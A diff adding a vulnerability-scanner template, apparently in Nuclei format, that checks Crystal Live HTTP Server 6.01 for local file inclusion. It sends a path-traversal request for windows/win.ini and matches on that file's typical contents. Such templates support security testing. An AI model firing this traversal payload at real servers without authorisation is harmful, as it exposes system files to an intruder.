@@ -1,0 +1,30 @@
+id: crystal-live-server-lfi
+name: Crystal Live HTTP Server 6.01 - Local File Inclusion
+author: 0x_Akoko
+severity: high
+description: Crystal Live HTTP Server 6.01 is vulnerable to local file inclusion.
+tags:
+- lfi
+- crystal
+- vuln
+- nuclei
+references:
+- https://cxsecurity.com/issue/WLB-2019110127
+info:
+  cwe-id: CWE-23
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /../../../../../../../../../../../../windows/win.ini
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - bit app support
+    - fonts
+    - extensions
